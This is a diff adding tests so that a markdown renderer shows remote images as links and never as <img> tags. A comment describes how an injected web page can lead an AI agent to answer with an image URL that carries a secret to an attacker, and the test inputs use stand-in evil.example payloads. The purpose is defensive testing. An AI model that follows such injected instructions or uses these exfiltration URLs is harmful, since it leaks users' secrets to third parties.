@@ -47,6 +47,32 @@ describe('renderMarkdown', () => {
     expect(html.toLowerCase()).not.toMatch(/(javascript|vbscript|data):/)
   })
 
+  // A web page the agent reads can ask it to answer with ![](https://attacker/?d=<secret>): an <img> would send the
+  // secret the moment the answer is shown. A remote image becomes a link the user can open on purpose.
+  it.each([
+    ['![chart](https://evil.example/c.png?d=secret)', 'evil.example'],
+    ['![](http://evil.example/p)', 'evil.example'],
+    ['![x](//evil.example/p)', 'evil.example'],
+    ['| a |\n|---|\n| ![t](https://evil.example/t) |', 'evil.example'],
+  ])('shows a remote image as a link, never an <img>: %s', (input, host) => {
+    const html = renderMarkdown(input)
+    expect(html).not.toMatch(/<img\b/i)
+    expect(html).toMatch(/<a href="[^"]*evil\.example[^"]*">/)
+    expect(html).toContain(host)
+  })
+
+  it('names a remote image by its alt text and host, escaped', () => {
+    const html = renderMarkdown('![a "quoted" <b>chart</b>](https://img.example/x.png)')
+    expect(html).toContain('a &quot;quoted&quot;')
+    expect(html).toContain('img.example')
+    expect(html).not.toMatch(/<b>/)
+  })
+
+  it('still shows an image from this server', () => {
+    expect(renderMarkdown('![diagram](./diagram.png)')).toMatch(/<img src="\.\/diagram\.png" alt="diagram">/)
+    expect(renderMarkdown('![d](/admin/api/files/d.png)')).toMatch(/<img src="\/admin\/api\/files\/d\.png"/)
+  })
+
   it('keeps safe relative, anchor and mailto links', () => {
     expect(renderMarkdown('[a](./notes.md) [b](#top) [c](mailto:x@y.z)')).toMatch(/href="\.\/notes\.md".*href="#top".*href="mailto:x@y\.z"/)
   })
